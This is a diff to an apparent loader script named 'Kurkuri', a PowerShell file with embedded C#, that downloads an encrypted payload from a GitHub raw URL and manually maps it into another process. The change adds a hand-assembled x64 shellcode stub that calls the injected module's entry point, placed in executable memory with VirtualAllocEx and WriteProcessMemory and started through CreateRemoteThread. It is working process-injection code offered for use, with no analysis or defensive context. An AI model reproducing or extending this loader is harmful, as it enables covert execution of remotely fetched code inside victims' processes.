@@ -4,7 +4,7 @@ $LocalPayload = ''
 $PayloadUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/payload.enc'
 $LicUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20261229-021936'
+$LoaderRev = 'kurkuri-rev-20261229-022616'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -737,10 +737,33 @@ namespace Kurkuri
                     long res;
                     RemoteCall(hp, addTable, baseAddr + (long)exRva, exSz / 12, baseAddr, out res);
                 }
+                byte[] stub = new byte[39];
+                int so = 0;
+                stub[so++] = 0x48; stub[so++] = 0x83; stub[so++] = 0xEC; stub[so++] = 0x28;
+                stub[so++] = 0x48; stub[so++] = 0xB9; Buffer.BlockCopy(BitConverter.GetBytes(baseAddr), 0, stub, so, 8); so += 8;
+                stub[so++] = 0xBA; stub[so++] = 0x01; stub[so++] = 0x00; stub[so++] = 0x00; stub[so++] = 0x00;
+                stub[so++] = 0x4D; stub[so++] = 0x31; stub[so++] = 0xC0;
+                stub[so++] = 0x48; stub[so++] = 0xB8; Buffer.BlockCopy(BitConverter.GetBytes(baseAddr + (long)entryRva), 0, stub, so, 8); so += 8;
+                stub[so++] = 0xFF; stub[so++] = 0xD0;
+                stub[so++] = 0x48; stub[so++] = 0x83; stub[so++] = 0xC4; stub[so++] = 0x28;
+                stub[so++] = 0xC3;
+                IntPtr stubMem = VirtualAllocEx(hp, IntPtr.Zero, new UIntPtr(64), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+                if (stubMem == IntPtr.Zero)
+                {
+                    VirtualFreeEx(hp, alloc, UIntPtr.Zero, MEM_RELEASE);
+                    return false;
+                }
+                if (!WriteProcessMemory(hp, stubMem, stub, new UIntPtr((uint)stub.Length), out wr))
+                {
+                    VirtualFreeEx(hp, stubMem, UIntPtr.Zero, MEM_RELEASE);
+                    VirtualFreeEx(hp, alloc, UIntPtr.Zero, MEM_RELEASE);
+                    return false;
+                }
                 uint tid;
-                IntPtr th = CreateRemoteThread(hp, IntPtr.Zero, UIntPtr.Zero, new IntPtr(baseAddr + (long)entryRva), alloc, 0, out tid);
+                IntPtr th = CreateRemoteThread(hp, IntPtr.Zero, UIntPtr.Zero, stubMem, IntPtr.Zero, 0, out tid);
                 if (th == IntPtr.Zero)
                 {
+                    VirtualFreeEx(hp, stubMem, UIntPtr.Zero, MEM_RELEASE);
                     VirtualFreeEx(hp, alloc, UIntPtr.Zero, MEM_RELEASE);
                     return false;
                 }
@@ -748,6 +771,7 @@ namespace Kurkuri
                 uint code = 0;
                 GetExitCodeThread(th, out code);
                 CloseHandle(th);
+                VirtualFreeEx(hp, stubMem, UIntPtr.Zero, MEM_RELEASE);
                 ok = code != 0 && code != 259;
             }
             catch { ok = false; }
